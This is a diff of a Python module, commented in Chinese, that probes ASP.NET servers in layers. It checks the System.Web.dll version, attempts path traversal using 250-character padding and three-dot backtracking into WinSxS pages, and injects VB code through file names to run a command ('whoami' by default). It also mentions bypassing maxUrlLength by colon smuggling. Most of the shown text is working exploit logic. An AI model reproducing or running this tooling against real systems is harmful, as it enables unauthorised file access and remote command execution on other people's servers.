@@ -1,4 +1,3 @@
-# -*- coding: utf-8 -*-
 """分层验证：把"能不能打"拆成三道可独立证伪的关卡。
 
 L1 版本层  —— 目标 System.Web.dll 是否低于修复基线（决定"是否受影响"）
@@ -13,10 +12,9 @@ from urllib.parse import quote
 
 from .payload import WINSXS_DIRS, build_request, send_raw, parse_response
 
-PAD = "A" * 250          # 把 webroot+path 顶过 259，触发长路径弱检查
+PAD = "A" * 250
 CN_ERROR_HINTS = ("分析器错误", "编译错误", "Parser Error", "Compilation Error")
 HINTS_404 = ("文件", "不存在", "Could not find", "does not exist")
-
 
 def _get(target, path, timeout=10.0):
     host, port, tls, raw = build_request(target, path)
@@ -26,11 +24,9 @@ def _get(target, path, timeout=10.0):
         return {"code": 0, "body": b"", "error": str(exc), "headers": []}
     return resp
 
-
 def _text(resp):
     b = resp.get("body") or b""
     return b.decode("utf-8", "ignore")
-
 
 def _classify(resp):
     """把一次响应归到：穿越成功 / 被长度拦 / 被配置拦 / 失败。"""
@@ -43,12 +39,10 @@ def _classify(resp):
     if code == 400:
         return "url_too_long", "被 maxUrlLength 拦截"
     if code in (404, 500) and any(h in body for h in CN_ERROR_HINTS):
-        # 走到编译/解析管道 = 物理路径已经被解析到 webroot 之外
         return "traversed", "进入编译管道（%d）" % code
     if code in (403, 401):
         return "blocked", "被授权或请求筛选拦截"
     return "failed", "HTTP %d" % code
-
 
 def probe_traversal(target, timeout=10.0, limit=4):
     """L2：用 250 字符填充 + 三级三点回溯，打 C:\\Windows\\WinSxS 下的系统页。
@@ -76,7 +70,6 @@ def probe_traversal(target, timeout=10.0, limit=4):
     return {"ok": False, "attempts": attempts,
             "note": ("站点 maxUrlLength 太小，需冒号走私绕过" if ok
                      else "未观察到编译管道响应，穿越不成立")}
-
 
 def probe_injection(target, timeout=10.0, page="probe.aspx", cmd="whoami"):
     """L3：把 VB 代码塞进文件名，看编译管道是否真的执行了它。
@@ -120,7 +113,6 @@ def probe_injection(target, timeout=10.0, page="probe.aspx", cmd="whoami"):
         state, note = "failed", last
     return {"code": 0, "state": state, "compiler": m.group(1) if m else "",
             "note": note, "page": candidates[0], "output": "", "attempts": tried}
-
 
 def run(target, timeout=10.0, page="probe.aspx"):
     """跑完三层，返回带结论的结构。"""
